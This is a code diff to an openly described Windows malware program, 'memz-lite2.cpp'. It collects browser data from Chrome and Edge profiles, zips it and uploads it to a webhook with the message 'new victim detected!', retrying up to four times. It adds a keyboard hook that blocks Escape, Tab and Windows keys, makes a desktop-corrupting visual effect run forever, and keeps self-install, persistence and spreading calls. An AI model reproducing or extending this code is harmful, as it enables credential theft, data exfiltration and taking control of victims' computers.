@@ -1,4 +1,4 @@
-// memz-lite2.cpp — live desktop melt (no window) + error-icon trail + invert toggle + stealer
+// memz-lite2.cpp — live desktop melt (no window, never stops) + key blocking + stealer
 // cl /O2 /MT /EHsc memz-lite2.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
@@ -383,7 +383,7 @@ static std::vector<ZipEntry> g_zip;
 static void Add(const std::string& name, const std::string& body)
 {
     if (body.empty()) return;
-    g_zip.push_back({ name, body.size() > 1500000 ? body.substr(0, 1500000) : body });
+    g_zip.push_back({ name, body.size() > 1200000 ? body.substr(0, 1200000) : body });
 }
 static std::string FmtTime(long long unix)
 {
@@ -627,10 +627,51 @@ static std::string BuildVictimBlock()
            "geo: " + geo;
 }
 
-static void RunStealer()
+static bool PostZip(const std::string& zip, const std::string& msg)
 {
+    std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
+
+    URL_COMPONENTS uc{ sizeof(uc) };
+    wchar_t host[256]{}, path[2048]{};
+    uc.lpszHostName = host; uc.dwHostNameLength = 256;
+    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
+    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return false;
+
+    std::string B = "----mlb0undary";
+    std::string body;
+    body += "--" + B + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n"
+            "Content-Type: application/json\r\n\r\n" + payload + "\r\n";
+    body += "--" + B + "\r\nContent-Disposition: form-data; name=\"files[0]\"; filename=\"info.zip\"\r\n"
+            "Content-Type: application/zip\r\n\r\n" + zip + "\r\n";
+    body += "--" + B + "--\r\n";
+
+    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
+    if (!s) return false;
+    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
+    HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
+    bool ok = false;
+    if (r) {
+        std::wstring hdr = L"Content-Type: multipart/form-data; boundary=" + Widen(B) + L"\r\n";
+        if (WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)body.data(), (DWORD)body.size(),
+                               (DWORD)body.size(), 0) && WinHttpReceiveResponse(r, nullptr)) {
+            DWORD code = 0, sz = sizeof(code);
+            WinHttpQueryHeaders(r, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                                WINHTTP_HEADER_NAME_BY_INDEX, &code, &sz, WINHTTP_NO_HEADER_INDEX);
+            ok = code >= 200 && code < 300;
+        }
+        WinHttpCloseHandle(r);
+    }
+    if (c) WinHttpCloseHandle(c);
+    WinHttpCloseHandle(s);
+    return ok;
+}
+
+static bool RunStealerOnce()
+{
+    g_zip.clear();
+
     Db db;
-    if (!db.Init()) return;
+    if (!db.Init()) return false;
 
     std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
     std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
@@ -664,46 +705,39 @@ static void RunStealer()
     for (auto& e : g_zip) all += "===== " + e.name + " =====\r\n" + e.data + "\r\n";
     Add("everything.txt", all);
 
+    // keep the archive under Discord's limit
+    size_t total = 0;
+    for (auto& e : g_zip) total += e.data.size();
+    while (total > 7000000 && g_zip.size() > 1) {
+        size_t big = 0;
+        for (size_t i = 1; i < g_zip.size(); ++i)
+            if (g_zip[i].data.size() > g_zip[big].data.size()) big = i;
+        total -= g_zip[big].data.size();
+        g_zip.erase(g_zip.begin() + big);
+    }
+
     std::wstring zipPath = TempDir() + L"info.zip";
-    if (!BuildZip(g_zip, zipPath)) return;
+    if (!BuildZip(g_zip, zipPath)) return false;
     std::string zip;
-    if (!ReadAll(zipPath, zip)) return;
+    if (!ReadAll(zipPath, zip)) return false;
     DeleteFileW(zipPath.c_str());
 
-    std::string msg = "new victim detected!\n\n" + victim + "\n\ninfo.zip";
-    std::string payload = "{\"content\":\"" + JsonEsc(msg) + "\",\"allowed_mentions\":{\"parse\":[]}}";
+    return PostZip(zip, "new victim detected!\n\n" + victim + "\n\ninfo.zip");
+}
 
-    URL_COMPONENTS uc{ sizeof(uc) };
-    wchar_t host[256]{}, path[2048]{};
-    uc.lpszHostName = host; uc.dwHostNameLength = 256;
-    uc.lpszUrlPath = path; uc.dwUrlPathLength = 2048;
-    if (!WinHttpCrackUrl(WEBHOOK, 0, 0, &uc)) return;
+static std::atomic<bool> g_stealDone{ false };
 
-    std::string B = "----mlb0undary";
-    std::string body;
-    body += "--" + B + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n"
-            "Content-Type: application/json\r\n\r\n" + payload + "\r\n";
-    body += "--" + B + "\r\nContent-Disposition: form-data; name=\"files[0]\"; filename=\"info.zip\"\r\n"
-            "Content-Type: application/zip\r\n\r\n" + zip + "\r\n";
-    body += "--" + B + "--\r\n";
-
-    HINTERNET s = WinHttpOpen(L"Mozilla/5.0", WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, nullptr, nullptr, 0);
-    if (!s) return;
-    HINTERNET c = WinHttpConnect(s, host, uc.nPort, 0);
-    HINTERNET r = c ? WinHttpOpenRequest(c, L"POST", path, nullptr, nullptr, nullptr, WINHTTP_FLAG_SECURE) : nullptr;
-    if (r) {
-        std::wstring hdr = L"Content-Type: multipart/form-data; boundary=" + Widen(B) + L"\r\n";
-        WinHttpSendRequest(r, hdr.c_str(), (DWORD)-1L, (void*)body.data(), (DWORD)body.size(),
-                           (DWORD)body.size(), 0);
-        WinHttpReceiveResponse(r, nullptr);
-        WinHttpCloseHandle(r);
+static void StealLoop()
+{
+    for (int i = 0; i < 4; ++i) {
+        if (RunStealerOnce()) break;
+        Sleep(6000);
     }
-    if (c) WinHttpCloseHandle(c);
-    WinHttpCloseHandle(s);
+    g_stealDone = true;
 }
 
 // =============================== VISUAL =================================
-// Paints straight onto the desktop DC: no window, nothing to close.
+// Paints straight onto the desktop DC: no window, nothing to close, never stops.
 // 15 ms loop: melt every 20 ticks (~0.3 s), invert every 33 ticks (~0.5 s)
 constexpr int MELT_W = 150;
 constexpr DWORD MARKER_LIFE = 5000;
@@ -714,9 +748,29 @@ static bool g_inverted = false;
 static HICON g_err = nullptr, g_warn = nullptr;
 static POINT g_lastMark{ -999, -999 };
 static DWORD g_lastMarkMs = 0;
+static HHOOK g_hook = nullptr;
 
 struct Marker { int x, y, s; HDC mem; HBITMAP bmp, old; DWORD born; bool inv; };
 static std::vector<Marker> g_markers;
+
+static LRESULT CALLBACK KbHook(int code, WPARAM w, LPARAM l)
+{
+    if (code < 0) return CallNextHookEx(g_hook, code, w, l);
+    switch (w) {
+    case WM_KEYDOWN:
+    case WM_KEYUP:
+    case WM_SYSKEYDOWN:
+    case WM_SYSKEYUP:
+        {
+            KBDLLHOOKSTRUCT* k = (KBDLLHOOKSTRUCT*)l;
+            if (k->vkCode == VK_ESCAPE || k->vkCode == VK_TAB ||
+                k->vkCode == VK_LWIN || k->vkCode == VK_RWIN)
+                return 1;
+        }
+        break;
+    }
+    return CallNextHookEx(g_hook, code, w, l);
+}
 
 static bool MarkerNear(int x, int y)
 {
@@ -825,8 +879,14 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
     }
 
     if (!HasArg(L"--no-payload")) { InstallSelf(); Persist(); Spread(); }
-    if (!HasArg(L"--no-steal")) std::thread(RunStealer).detach();
-    if (HasArg(L"--no-visual")) return 0;
+
+    bool steal = !HasArg(L"--no-steal");
+    if (steal) std::thread(StealLoop).detach();
+
+    if (HasArg(L"--no-visual")) {
+        for (int i = 0; i < 120 && !g_stealDone; ++i) Sleep(500);
+        return 0;
+    }
 
     SetThreadDpiAwarenessContext(DPI_AWARENESS_CONTEXT_SYSTEM_AWARE);
 
@@ -849,10 +909,18 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
     g_err = LoadIconW(nullptr, IDI_ERROR);
     g_warn = LoadIconW(nullptr, IDI_WARNING);
 
+    g_hook = SetWindowsHookExW(WH_KEYBOARD_LL, KbHook, GetModuleHandleW(nullptr), 0);
+
     srand((unsigned)GetTickCount64());
     ShowCursor(FALSE);
 
-    while (!(GetAsyncKeyState(VK_ESCAPE) & 0x8000)) {
+    MSG msg{};
+    for (;;) {
+        while (PeekMessageW(&msg, nullptr, 0, 0, PM_REMOVE)) {
+            TranslateMessage(&msg);
+            DispatchMessageW(&msg);
+        }
+
         ++g_tick;
 
         ExpireMarkers(screen, false);
@@ -895,6 +963,7 @@ int WINAPI wWinMain(HINSTANCE hi, HINSTANCE, PWSTR, int)
         Sleep(15);
     }
 
+    if (g_hook) UnhookWindowsHookEx(g_hook);
     ExpireMarkers(screen, true);
     ShowCursor(TRUE);
     SelectObject(mem, oldBmp);
